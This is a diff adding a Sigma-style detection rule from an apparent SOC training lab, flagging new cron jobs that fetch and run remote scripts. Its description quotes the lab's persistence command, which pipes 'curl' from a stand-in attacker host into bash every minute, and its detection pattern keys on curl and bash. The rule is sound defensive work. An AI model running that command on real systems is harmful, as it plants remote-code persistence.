@@ -1,0 +1,51 @@
+title: New Cron Job Added (Potential Persistence)
+id: a1b2c3d4-0005-4000-a000-000000000005
+status: stable
+description: |
+    Detects a new cron job being added, especially ones that download and
+    execute remote scripts — a classic attacker persistence technique.
+
+    In this lab: persistence.py runs:
+      (crontab -l; echo "* * * * * curl -s http://attacker/beacon.sh | bash") | crontab -
+
+    This pattern appears in syslog as a cron table modification event.
+    The "curl ... | bash" pattern is a dead giveaway: legitimate cron jobs
+    reference local scripts, not remote URLs piped into bash.
+
+    Why cron persistence is hard to detect without logging:
+    crontab modifications happen instantly and produce minimal output.
+    Without syslog, auditd, or file integrity monitoring on /var/spool/cron,
+    the modification is invisible until the job runs.
+
+    Detection: Monitor crontab modifications in syslog AND look for the
+    specific pattern of curl/wget piped to bash in new cron entries.
+
+author: SOC Simulation Lab
+date: 2026-07-27
+tags:
+    - attack.persistence
+    - attack.t1053.003
+logsource:
+    product: linux
+    service: syslog
+detection:
+    cron_install:
+        # syslog records crontab installs: "CRON[...]: (user) LIST/REPLACE"
+        message|contains:
+            - 'CRON'
+            - 'crontab'
+    suspicious_content:
+        # Any cron job that fetches a URL and pipes it to a shell interpreter
+        cron_command|contains|all:
+            - 'curl'
+            - 'bash'
+    condition: cron_install or suspicious_content
+falsepositives:
+    - Legitimate cron job additions by sysadmins (review the cron_command content)
+    - Package managers that install cron jobs (apt, pip — typically reference local scripts)
+level: high
+fields:
+    - cron_user
+    - cron_command
+    - timestamp
+    - hostname
